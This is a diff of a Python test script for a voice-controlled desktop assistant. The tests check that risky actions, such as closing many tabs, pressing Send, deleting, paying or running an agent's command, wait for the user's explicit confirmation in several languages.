     go(); here(s, "Stop."); time.sleep(.1); one = stops(); go(); here(s, "Stop."); time.sleep(.1); two = stops(); go(); hear(s, "Stop."); time.sleep(.6); late_ = stops(); hear(s, "Stop."); time.sleep(.1); return (one, two, late_, stops()) == (1, 2, 2, 3) or print("   ", one, two, late_, stops())
 def stop_counts_while_the_window_is_found():      # the planner once forgot it as it began, did all of the request and then said "Stopped"
-    s, pressed_, _ = planned(); w = s.desktop.current(); s.desktop.current = lambda: (time.sleep(.4), w)[1]; s.jobs.put((1, "Add a lamp", [], None)); time.sleep(.2); s.stop(); time.sleep(1); return pressed_ == [] and s.active is None
+    s, pressed_, _ = planned(); w = s.desktop.current(); s.desktop.current = lambda: (time.sleep(.4), w)[1]; s.jobs.put((1, "Add a lamp", [], None)); time.sleep(.2); s.stop(); settle(1); return pressed_ == [] and s.active is None
 def cancel_with_the_local_voice():
     s, did = working(); s.alone, s.voice.hush, s.voice.go_on, s.ears.level, s.ears.peak = True, lambda: None, lambda: None, 1.0, 0.0; s.mode, s.speaking = "", False
     def say(text): now = time.perf_counter(); s.takes_turn(text, now - .5, now)
-    say(FORM); time.sleep(1.6); say("Cancel that and print the list."); a = time.perf_counter(); time.sleep(1.4); return [words.clean(g) for g, _ in did] == [words.clean(FORM), ["stopped"], ["print", "the", "list"]] and did[1][1] - a < .5
+    say(FORM); time.sleep(1.6); say("Cancel that and print the list."); a = time.perf_counter(); settle(1.4); return [words.clean(g) for g, _ in did] == [words.clean(FORM), ["stopped"], ["print", "the", "list"]] and did[1][1] - a < .5
 def an_agents_command_is_asked_every_time():    # the same words run what stands in a file, and that can be another one by then. A plain question of his is no wish to be told later either
     import habits, tempfile, tongue, workers as W
-    s = fresh(); w = W.Worker.__new__(W.Worker); w.lock, w.state, w.step, w.claude, w.name, w.card, w.save, w.once = threading.RLock(), "working", "", None, "Harbor", lambda: None, lambda: None, lambda what: w.did.append(what)
-    w.yes, w.changed, w.did, w.named, w.own = set(), [], [], None, Path(tempfile.mkdtemp(dir=SCRATCH)); w.team = Fake(door=threading.Lock(), host=Fake(approve=lambda what, item: s.approve(what, [item]), meetings=None, addons={}))
+    s, tripped = fresh(), []; w = W.Worker.__new__(W.Worker); w.lock, w.state, w.step, w.claude, w.name, w.card, w.save, w.once = threading.RLock(), "working", "", None, "Harbor", lambda: None, lambda: None, lambda what: w.did.append(what)
+    w.yes, w.changed, w.did, w.named, w.guide, w.log, w.own = set(), [], [], None, ({}, ""), Fake(asked=[]), Path(tempfile.mkdtemp()); w.team = Fake(door=threading.Lock(), host=Fake(approve=lambda what, item: s.approve(what, [item]), meetings=None, addons={}))
     def runs(answer):
         n = len(w.did); t = threading.Thread(target=lambda: attempt(lambda: w.unsealed("rem npm start", W.bundle(), 20)), daemon=True); t.start(); end = time.time() + 5
         while not s.pending and time.time() < end: time.sleep(.001)
@@ -1021,7 +1424,7 @@ def an_agents_command_is_asked_every_time():    # the same words run what stands
         says(s, "Let Harbor run this on your PC, with internet?"); time.sleep(.05); hear(s, answer); t.join(8); return len(w.did) > n
     def attempt(do):
         try: do()
-        except Exception: pass
+        except Exception as e: tripped.append(repr(e))
     real, W.pc.later = W.pc.later, lambda *a: None
     try: ran = [runs(x) for x in ("Yes, do it.", "Yes, do it.", "No.")]
     finally: W.pc.later = real
@@ -1029,7 +1432,24 @@ def an_agents_command_is_asked_every_time():    # the same words run what stands
     def watch(code, said): tongue.use(code); h.host = Fake(said=said, approve=lambda what, item="": asked_.append(said) and False); attempt(lambda: h.his("watch", "Tell you when the page changes"))
     try: [watch(*x) for x in (("en", "Tell me the time"), ("de", "Sag mir die Uhrzeit"), ("en", "Tell me when the page changes"), ("de", "Sag mir, wenn sich die Seite ändert"))]
     finally: tongue.use(before)
-    return ran == [True, True, False] and asked_ == ["Tell me the time", "Sag mir die Uhrzeit"] or print("   ", ran, asked_)
+    return ran == [True, True, False] and asked_ == ["Tell me the time", "Sag mir die Uhrzeit"] or print("   ", ran, asked_, tripped)
+
+def many_tabs_close_only_after_a_yes_to_the_list():      # and one that he went to while the card was up is not among them any more
+    import manytabs, pilot, surf
+    tab = lambda i, on=False, more="": dict(id=i, label=f"Video {i} - YouTube", selected=on, el=Fake(CachedName=f"Video {i} - YouTube{more}")); out = []
+    for yes in (False, True):
+        closed, cards, on = [], [], [1]; tabs = lambda: [tab(i, i == on[0], " - Audio playing" * (i == 4)) for i in (1, 2, 3, 4) if i not in closed]
+        page = Fake(at=dict(window_id=5), app="chrome.exe", glance=lambda: Fake(tabs=tabs()), doc=None, which=lambda: None, close_tab=lambda only: (closed.append(on[0]), on.__setitem__(0, 1)))
+        def approve(what, item="", many=()): cards.append([x for x in many if x[:1].isdigit()]); on[0] = 3; return yes
+        host = Fake(approve=approve, terppilot=Fake(check=lambda: None, waited=0, report="", past=None)); s = surf.Surf(host); s.show = lambda p, t: on.__setitem__(0, t["id"]); s.there = lambda p: None
+        c = manytabs.Closer(s, page); c.look = lambda t: (c.show(t), page.__dict__.update(doc=Fake(CurrentName=t["label"])), Fake(why="", url="https://www.youtube.com/watch?v=1"))[2]
+        real = manytabs.privacy.names.shut, manytabs.sent.BOOK.shut; manytabs.privacy.names.shut = manytabs.sent.BOOK.shut = lambda *a: None
+        try: c.run("youtube")
+        except pilot.No: pass
+        finally: manytabs.privacy.names.shut, manytabs.sent.BOOK.shut = real
+        out.append((closed, cards))
+    names = [["1. Video 2 - YouTube", "2. Video 3 - YouTube"]]
+    return out == [([], names), ([2], names)] or print("   ", out)
 
 def a_note_goes_only_when_he_wants_it_gone():      # a page may ask for it in the same moment, so his words have to say it: not a routine about notes, not a time, and not "do not forget"
     import pins, tongue
@@ -1046,14 +1466,120 @@ def a_note_goes_only_when_he_wants_it_gone():      # a page may ask for it in th
     finally: pins.undo = real; tongue.use(before)
     return not out or print("   ", out)
 
+def closing_many_windows_asks_once_with_all_of_them():      # and a no closes none
+    import windowing as W, undo
+    rows = [dict(window_id=n, pid=n, app_name="notes.exe", title=t) for n, t in ((1, "Plan"), (2, "Bills"))]; cards, closed, out = [], [], []
+    keep = W.gaming.closed, W.native.home, W.native.popups, W.system.u, W.pc.frame, undo.note, W.Windowing.name
+    try:
+        W.gaming.closed, W.native.home, W.native.popups, W.system.u, undo.note, W.Windowing.name = lambda *a: None, lambda n: 0, lambda n: [], Fake(IsWindow=lambda n: True), lambda *a, **k: None, lambda self, x: x["title"]
+        W.pc.frame = lambda act, n: closed.append((act, n))
+        for yes in (False, True):
+            cards.clear(); closed.clear(); h = Fake(terppilot=Fake(check=lambda: None, waited=0.0, guest=None), desktop=Fake(windows=lambda: rows), approve=lambda what, item="", many=(): cards.append((what, list(many), list(closed))) or yes)
+            try: W.Windowing(h).do_close_all({}, None)
+            except W.Declined: pass
+            out.append((list(cards), list(closed)))
+    finally: W.gaming.closed, W.native.home, W.native.popups, W.system.u, W.pc.frame, undo.note, W.Windowing.name = keep
+    card = [("Close 2 windows", ["Plan", "Bills"], [])]
+    return out == [(card, []), (card, [("close", 1), ("close", 2)])] or print("   ", out)
+
+def one_yes_for_a_key_pressed_often_covers_only_the_same_question():
+    import keys as K
+    def run(questions, yes):
+        cards, pressed, left = [], [], list(questions); L = Fake(check=lambda: None, card=None, past=Fake(busy=False)); real = L.approve = lambda what, chosen=(), *more: cards.append(what) or yes
+        k = K.Keys(Fake(terppilot=L)); k.state = k.spot = lambda w: 0; k.text = lambda *a: False; k.front = lambda: 1; k.changed = lambda *a: ""; k.rest = lambda s: None; k.after = lambda *a: "done"
+        def one(window, name):
+            what = left.pop(0); L.card = dict(what=what) if what else None
+            if what and not L.approve(what, []): raise PermissionError(what)
+            pressed.append(name); return True
+        k.one = one
+        try: k.press(Fake(read=lambda: None), "delete", len(questions))
+        except (PermissionError, K.Trouble): pass
+        return cards, len(pressed), L.approve is real
+    same, other, late, no = run(["Press delete"] * 3, True), run(["Press delete", "Delete account", "Press delete"], True), run(["", "Press delete"], True), run(["Press delete"] * 3, False)
+    return (same, other, late, no) == ((["Press delete, 3 times"], 3, True), (["Press delete, 3 times"], 1, True), ([], 1, True), (["Press delete, 3 times"], 0, True)) or print("   ", same, other, late, no)
+
+def a_resting_mouse_asks_before_a_risky_button():
+    import dwell as D
+    def run(says, yes, after=None, kind="left", lies=(), around=("", False), drag=None):
+        cards, pressed, now = [], [], [says]; thing = 1, 11, "it"
+        hand = Fake(says=lambda at: list(now[0]), where=lambda: (5, 5), window=lambda at: thing[:2], look=lambda at: thing, put=lambda at: True, press=lambda kind, at=None: pressed.append(kind) or True, lies=lambda at: list(lies), around=lambda at, own: around, drop=lambda at=None: pressed.append("drop") or True)
+        def approve(what, item=""): cards.append((what, list(pressed))); now[0] = after or says; return yes
+        d = D.Dwell(Fake(s=Fake(own=()), approve=approve, push=lambda **k: None, log=lambda *a, **k: None, live=True), hand); d.on = me = object(); d.rest.thing, d.kind, d.drag = thing, kind, drag; real, D.gaming.closed = D.gaming.closed, lambda *a: None
+        try: d.click(me, (5, 5), 1.0); waits(lambda: not d.asking, 5)
+        finally: D.gaming.closed = real
+        return [w for w, _ in cards], pressed, all(not p for _, p in cards)
+    send = ['Press "Send", where the mouse rested']
+    out = run(["Send"], False), run(["Send"], True), run(["Send"], True, ["Delete account"]), run(["Next"], False)
+    held, bin_, setup = ((90, 90), 1, 1.0), [("ListItem", "Recycle Bin")], [("ListItem", "setup.ps1")]; sure = "Are you sure you want to permanently delete this file?"
+    more = run([], False, lies=bin_, drag=held), run([], True, lies=bin_, drag=held), run([], True, lies=[("ListItem", "Photos")], drag=held), run([], False, kind="double", lies=setup), run([], True, kind="double", lies=setup), run(["Yes"], False, around=(sure, True)), run(["Yes"], True, around=("Open it?", True))
+    drop, start, yes = ['Drop that on "Recycle Bin"'], ["Run setup.ps1"], [f'Press "Yes": {sure}']
+    return (out == ((send, [], True), (send, ["left"], True), (send, [], True), ([], ["left"], True))
+            and more == ((drop, [], True), (drop, ["drop"], True), ([], ["drop"], True), (start, [], True), (start, ["double"], True), (yes, [], True), ([], ["left"], True))) or print("   ", out, more)
+
+def a_first_part_never_needs_a_yes():
+    """While he is still talking only something may come up or scroll. Whatever is asked about today, or sends, deletes, buys, types, presses or closes, waits until he is done: in front, in the middle, and whatever the words come to."""
+    import re as r, app, begun, tongue
+    from pilot import TerpPilot
+    def starts(text, before=lambda s: None):
+        s, said, out = fresh(), text.split(), []; s.terppilot.served, s.terppilot.past = 0, Fake(job=1); before(s)
+        for n in range(len(said)):
+            part(s, " ".join(said[:n + 1]))
+            while not s.jobs.empty():
+                job = s.jobs.get()[3]; out.append(job.text); job.ends(dict(status="done", quick=True, steps=[dict(do="open")]), s.terppilot); s.begun.busy = False
+        return out
+    risky = dict(en=("send it to Priya", "send the mail", "delete the last three orders", "empty the trash", "buy the first one", "pay the bill", "post it on X", "reply yes to Sam", "transfer ten dollars to Bob", "press Enter", "click Send", "confirm it", "yes do it", "accept the offer",
+                     "submit the form", "sign out of my account", "uninstall Spotify", "shut down the PC", "close all windows", "type hello world", "write hi to Sam", "install the update", "format the drive", "call my bank", "tell Codex to push it", "turn off the firewall", "overwrite the file",
+                     "open the uninstaller", "open my wallet", "open the checkout", "open the settings", "open the last file"),
+                 de=("schick das an Priya", "lösch die letzte Bestellung", "kauf das erste", "drück Enter", "schließ alle Fenster", "schreib hallo", "bestätige das"), es=("envía el correo", "borra el último pedido", "compra el primero", "cierra todo", "escribe hola", "confirma el pago"))
+    ways = dict(en=("{} and open Notepad and then open Spotify", "open Notepad, {}, open Spotify and then scroll down"), de=("{} und öffne Notepad und dann öffne Spotify", "öffne Notepad und {} und öffne Spotify und scroll nach unten"), es=("{} y abre Notepad y luego abre Spotify", "abre Notepad y {} y abre Spotify y luego baja"))
+    was, bad = tongue.code, []
+    try:
+        for code, all_ in risky.items():
+            tongue.use(code); first, middle = ways[code]
+            for x in all_:
+                if got := starts(first.format(x)): bad.append((first.format(x), got))
+                got = starts(middle.format(x))
+                if [g.casefold().split()[-1] for g in got] not in ([], ["notepad"]): bad.append((middle.format(x), got))
+        tongue.use("en"); plain = starts("open Notepad and open Spotify and then scroll down a bit") == ["open Notepad", "open Spotify"]        # or all of this would prove nothing
+        s = fresh(); t, out = asked(s); says(s, "Delete the standing mat order?"); [part(s, x) for x in ("open", "open Notepad and", "open Notepad and open Spotify", "open Notepad and open Spotify and", "open Notepad and open Spotify and yes do it")]
+        time.sleep(.1); held = s.jobs.empty() and True not in out; s.answer(False, "test"); t.join(2)
+    finally: tongue.use(was)
+    kinds = {k for f in ("reflex", "tastes", "pointat") for k in r.findall(r'Reflex\("([a-z ]+)"', (Path(app.__file__).parent / f"{f}.py").read_text("utf-8"))} | {"click", "pc", "timer", "item", "erase", "close", "search", "field"}
+    through = {k for k in kinds if TerpPilot.lets(None, Fake(kind=k, value="https://www.youtube.com/"), Fake(url="https://a.example/"))}
+    ok = not bad and plain and held and through == begun.KINDS & kinds and begun.KINDS == {"app", "go", "tab", "far tab", "scroll"} and not any(TerpPilot.lets(None, Fake(kind="go", value=v), Fake(url="")) for v in ("https://bank.example/pay?to=bob", "https://a.example/logout"))
+    return ok or print("   ", bad, plain, held, through)
+
+
+def a_project_of_t3_code_that_he_did_not_name_is_shown_first():      # the model may pick any of them, and an agent works in it at once
+    import agents, pc
+    a, asked, there = agents.Agents.__new__(agents.Agents), [], [dict(id="p1", title="lamp-shop", folder="no/lamp"), dict(id="p2", title="weather notes", folder="no/weather")]
+    a.host, a.hub, a.turn = Fake(approve=lambda what, item="", **k: asked.append(what) and False), {"t3": Fake(projects=lambda: there)}, 0; a.private, a.look, a.been = lambda *x: "", lambda **k: [], lambda *x, **k: (dict(_project="p1"), [])
+    def shown(said, folder, **more):
+        asked.clear(); a.host.said = said
+        try: a.new(dict(app="T3 Code", text="Check the prices", folder=folder, **more))
+        except (pc.Declined, pc.Trouble): pass      # his no, or the folder that is not there
+        return "".join(asked)
+    said = "start a new thread in t3 code to check the prices"
+    model = lambda his, its: shown(said.replace("t3 code", f"t3 code with {his}"), "lamp-shop", **{"with": its})
+    if "GPT 6.3" not in model("gpt 3.6", "GPT 6.3") or model("gpt 6.3", "GPT 6.3") or "Opus" not in shown(said, "lamp-shop", **{"with": "Opus"}):       # the same digits the other way round are another model
+        return False
+    return "weather notes" in shown(said, "weather notes") and not shown(said, "lamp-shop") and not shown(said.replace("t3 code", "t3 code in the weather notes project"), "weather notes") and "lamp-shop" in shown(said.replace("t3 code", "t3 code in the weather notes project"), "lamp-shop")
+
 bad = 0
 came = {}
 CALLS = (swallowed_answer_is_told_again, heard_answer_is_not_told_again, question_after_an_order_is_what_runs, words_after_a_pause_do_not_run_the_first_ones_again, order_is_pressed_once_with_the_real_planner, cancel_reaches_the_real_planner, new_order_ends_the_old_one, cancel_and_the_new_order_in_two_breaths, order_without_a_cancel_waits_its_turn)
 HALF = sys.argv[1] if sys.argv[1:] else ""         # paint: only those in the stand-in for Paint. talk: all the others. They take a minute each, so lab/check.py runs the halves side by side
-side = [threading.Thread(target=lambda f=f: came.update({f: f()}), daemon=True) for f in CALLS if HALF != "paint"]; [t.start() for t in side]; [t.join(90) for t in side]        # mostly waiting, so side by side
-TESTS = (a_question_about_the_same_thing_is_not_ours, a_question_about_another_button_is_not_ours, half_a_sentence_is_no_yes, a_note_goes_only_when_he_wants_it_gone, an_agents_command_is_asked_every_time, last_buttons_ask_in_every_language, only_the_timer_he_named_goes, a_routine_asks_before_it_replaces_a_long_text, renames_only_the_files_he_heard_of, a_no_tells_what_was_done_already, opening_is_not_all_of_it, one_step_of_two_is_not_all, no_guessing_in_a_menu, closed_is_proof, a_folder_without_being_told_so, open_the_picture_is_not_the_pdf, no_and_then_something_else, a_no_ends_the_request, opens_folders_and_asks_for_programs, the_folder_with_that_very_name, proof_in_ordinary_windows, that_file_is_not_the_file_menu, report_after_a_stop, *CALLS, half_a_word_is_waited_for, what_this_pc_has_not_heard_yet_is_waited_for, cancel_is_told_from_content, stop_said_more_than_once, cancel_in_a_message_with_the_local_voice, cancel_in_a_message_after_a_pause, cancel_in_other_languages, cancel_at_a_question_is_a_no, a_question_of_his_is_no_yes, asked_back_he_hears_the_question_again, yes_with_a_no_in_it, no_and_what_else_he_says, stop_in_his_own_words, cancel_typed_in_the_bar, every_stop_counts, stop_counts_while_the_window_is_found, cancel_with_the_local_voice, taken_back_is_told_unless_something_new_began, two_things, the_rest_is_still_to_come, press_is_an_order, thinks_then_draws, said_like_news_but_meant_as_a_change, half_a_second_version_replaces_nothing, advice_goes_to_the_thinker, a_fact_for_the_voice_never_waits, half_a_sentence_corrects_nothing, on_hold_nothing_is_a_request, hold_on_while_it_works_is_no_hold, quiet_still_works_and_shows, yes_counts_while_quiet, dictation_types_and_ends, no_dictation_into_a_terminal, heard_twice_but_said_once, misheard_search_is_done_again, chatter_before_it_as_a_phrase_of_its_own, chatter_in_front, misheard_words_are_put_right, brain_starts_over_with_the_right_words, scrolling_ends_when_told, missed_request_still_runs, answered_instead_of_passed_on, odd_spacing_loses_no_words, still_talking_is_left_alone, passed_on_in_time_runs_once, order_after_a_remark, chat_is_left_alone, missed_answer_is_not_a_request, yes_to_another_question, right_question, button_that_changed_is_left_alone, quick_press_lands_on_the_button, quick_press_follows_a_button_that_moved, quick_press_drops_a_button_that_changed, quick_press_drops_when_something_lies_over_it, end_of_a_done_request_is_no_request, quick_press_drops_when_the_tab_changed, quick_press_obeys_stop, short_command_runs_before_the_voice_passes_it_on, passed_on_while_it_is_being_tried, not_for_here_goes_the_usual_way, same_short_command_twice, he_was_not_done_yet, short_command_and_then_some, heard_here_first, heard_here_and_a_bit_differently, heard_here_and_then_some, heard_here_twice, heard_here_in_the_middle_of_a_sentence, heard_here_behind_a_longer_request, heard_here_but_not_for_here, heard_here_while_the_voice_talks, heard_here_stops_at_once, two_spellings_of_a_number, long_order_starts_before_the_voice_passes_it_on, long_order_waits_while_he_goes_on, voice_was_faster_with_a_long_order, remark_after_the_deed, reacting_to_an_event_never_waits, complaint_is_not_a_request, heard_here_is_no_yes, complaint_is_written_down, late_goodbye_spares_the_next_call, deaf_call_starts_over, once, twice_if_said_twice, nothing_said, goes_on, late_word, stop_in_same_breath, stop_after_a_pause, yes_in_an_open_turn, leftover_of_a_yes, old_request_again, silent_voice_is_told_again, not_told_twice, yes_after, yes_before, yes_overlapping, voice_cannot_say_yes, unclear, no, stop, stop_when_idle, freezes, frozen_then_stopped, terminal_needs_a_yes, asked_to_hear_it_so_it_is_said, long_message_is_asked_about_shortly, a_call_starts_with_what_came_in_before, drawings_meant_for_paint, a_tree_is_a_tree, shapes_on_paper, undo_goes_where_the_drawing_is, the_page_ends_where_paint_ends_it, sliders_over_the_page_hide_no_corner, ink_beside_the_page_is_taken_back, a_full_page_with_a_thin_margin_is_full, nothing_on_the_page_is_drawn_over, it_lands_where_it_was_meant_to, undo_in_paint_spares_what_he_did_since, his_clipboard_waits_until_paint_has_taken_it, only_into_paint_itself, stopping_a_drawing_lets_the_model_go, an_old_drawing_never_reaches_a_new_one)
-assert HALF in ("", "paint", "talk"), HALF
+TESTS = (a_plain_yes_asks_under_a_question_in_every_language, half_a_sentence_is_no_yes, a_stop_is_heard_while_the_ears_write, talk_right_after_silent_waits_for_the_voice, a_voice_that_gave_up_ends_only_its_own, a_video_of_another_job_is_left_alone, a_text_that_arrives_as_keys_asks_like_a_key, the_account_address_hides_no_other_rule, a_note_goes_only_when_he_wants_it_gone, an_agents_command_is_asked_every_time, last_buttons_ask_in_every_language, a_next_that_places_the_order_asks, the_last_buttons_of_the_web_ask, only_the_timer_he_named_goes, a_routine_asks_before_it_replaces_a_long_text, only_he_goes_on_with_a_routine, renames_only_the_files_he_heard_of, a_no_tells_what_was_done_already, opening_is_not_all_of_it, one_step_of_two_is_not_all, no_guessing_in_a_menu, closed_is_proof, a_folder_without_being_told_so, no_and_then_something_else, a_no_ends_the_request, opens_folders_and_asks_for_programs, the_folder_with_that_very_name, proof_in_ordinary_windows, that_file_is_not_the_file_menu, report_after_a_stop, *CALLS, half_a_word_is_waited_for, what_this_pc_has_not_heard_yet_is_waited_for, cancel_is_told_from_content, stop_said_more_than_once, cancel_in_a_message_with_the_local_voice, cancel_in_a_message_after_a_pause, cancel_in_other_languages, cancel_at_a_question_is_a_no, a_question_of_his_is_no_yes, asked_back_he_hears_the_question_again, yes_with_a_no_in_it, no_and_what_else_he_says, stop_in_his_own_words, cancel_typed_in_the_bar, every_stop_counts, stop_counts_while_the_window_is_found, cancel_with_the_local_voice, taken_back_is_told_unless_something_new_began, two_things, the_rest_is_still_to_come, press_is_an_order, thinks_then_draws, said_like_news_but_meant_as_a_change, half_a_second_version_replaces_nothing, advice_goes_to_the_thinker, advice_while_the_first_half_is_not_taken_up, a_fact_for_the_voice_never_waits, half_a_sentence_corrects_nothing, on_hold_nothing_is_a_request, hold_on_while_it_works_is_no_hold, quiet_still_works_and_shows, yes_counts_while_quiet, dictation_types_and_ends, no_dictation_into_a_terminal, heard_twice_but_said_once, misheard_search_is_done_again, chatter_before_it_as_a_phrase_of_its_own, chatter_in_front, misheard_words_are_put_right, brain_starts_over_with_the_right_words, scrolling_ends_when_told, missed_request_still_runs, answered_instead_of_passed_on, odd_spacing_loses_no_words, still_talking_is_left_alone, passed_on_in_time_runs_once, order_after_a_remark, chat_is_left_alone, missed_answer_is_not_a_request, yes_to_another_question, right_question, button_that_changed_is_left_alone, quick_press_lands_on_the_button, quick_press_follows_a_button_that_moved, quick_press_drops_a_button_that_changed, quick_press_drops_when_something_lies_over_it, end_of_a_done_request_is_no_request, quick_press_drops_when_the_tab_changed, quick_press_obeys_stop, short_command_runs_before_the_voice_passes_it_on, passed_on_while_it_is_being_tried, not_for_here_goes_the_usual_way, same_short_command_twice, he_was_not_done_yet, short_command_and_then_some, heard_here_first, heard_here_and_a_bit_differently, heard_here_and_then_some, heard_here_twice, heard_here_in_the_middle_of_a_sentence, heard_here_behind_a_longer_request, heard_here_but_not_for_here, heard_here_while_the_voice_talks, heard_here_stops_at_once, two_spellings_of_a_number, long_order_starts_before_the_voice_passes_it_on, long_order_waits_while_he_goes_on, voice_was_faster_with_a_long_order, remark_after_the_deed, reacting_to_an_event_never_waits, complaint_is_not_a_request, heard_here_is_no_yes, complaint_is_written_down, late_goodbye_spares_the_next_call, deaf_call_starts_over, once, twice_if_said_twice, nothing_said, goes_on, late_word, stop_in_same_breath, stop_after_a_pause, yes_in_an_open_turn, leftover_of_a_yes, old_request_again, silent_voice_is_told_again, not_told_twice, yes_after, yes_before, yes_overlapping, yes_said_before_but_written_after, yes_and_is_not_over, yes_and_stop_ends_the_job, voice_cannot_say_yes, unclear, no, stop, stop_when_idle, freezes, a_half_heard_stop_holds_up_nothing_later, frozen_then_stopped, terminal_needs_a_yes, asked_to_hear_it_so_it_is_said, long_message_is_asked_about_shortly, a_call_starts_with_what_came_in_before, open_the_picture_is_not_the_pdf, drawings_meant_for_paint, a_tree_is_a_tree, shapes_on_paper, undo_goes_where_the_drawing_is, the_page_ends_where_paint_ends_it, nothing_on_the_page_is_drawn_over, it_lands_where_it_was_meant_to, undo_in_paint_spares_what_he_did_since, his_clipboard_waits_until_paint_has_taken_it, only_into_paint_itself, stopping_a_drawing_lets_the_model_go, an_old_drawing_never_reaches_a_new_one, sliders_over_the_page_hide_no_corner, ink_beside_the_page_is_taken_back, a_full_page_with_a_thin_margin_is_full, quiet_and_more_is_no_yes, quiet_and_a_request_beside_a_question_that_waits, programs_that_let_others_in_are_asked_about, not_quite_a_yes, a_question_about_the_same_thing_is_not_ours, stop_said_in_panic)
+TESTS += (a_question_about_another_button_is_not_ours, no_server_presses_in_his_game, many_tabs_close_only_after_a_yes_to_the_list)
+TESTS += (closing_many_windows_asks_once_with_all_of_them, one_yes_for_a_key_pressed_often_covers_only_the_same_question, a_resting_mouse_asks_before_a_risky_button,)
+TESTS += (shift_does_not_change_what_a_key_presses, enter_in_a_search_box_asks_in_no_language, keys_ask_under_any_name, a_click_counts_for_its_own_card,)
+assert HALF in ("", "paint", "talk", "talk1", "talk2"), HALF
+TESTS += (a_page_in_a_usual_window_sends_with_enter,)
+TESTS += (a_first_part_never_needs_a_yes, a_project_of_t3_code_that_he_did_not_name_is_shown_first)
+TESTS += (dictation_opens_once, dictation_passed_on_in_pieces, dictation_cannot_answer)
 TESTS = [f for f in TESTS if not HALF or ("Paint" in f.__code__.co_names) == (HALF == "paint")]
+TESTS = TESTS[int(HALF[-1]) - 1::2] if HALF[-1:].isdigit() else TESTS         # talk1 and talk2: every other one of them, because all of them together take longer than one test may
+side = [threading.Thread(target=lambda f=f: came.update({f: f()}), daemon=True) for f in CALLS if f in TESTS]; [t.start() for t in side]; [t.join(90) for t in side]        # mostly waiting, so side by side
 for f in TESTS:
     ok = came.get(f) if f in CALLS else f(); bad += not ok; print("PASS" if ok else "FAIL", f.__name__)
 print(f"{len(TESTS) - bad}/{len(TESTS)}"); sys.exit(bool(bad))
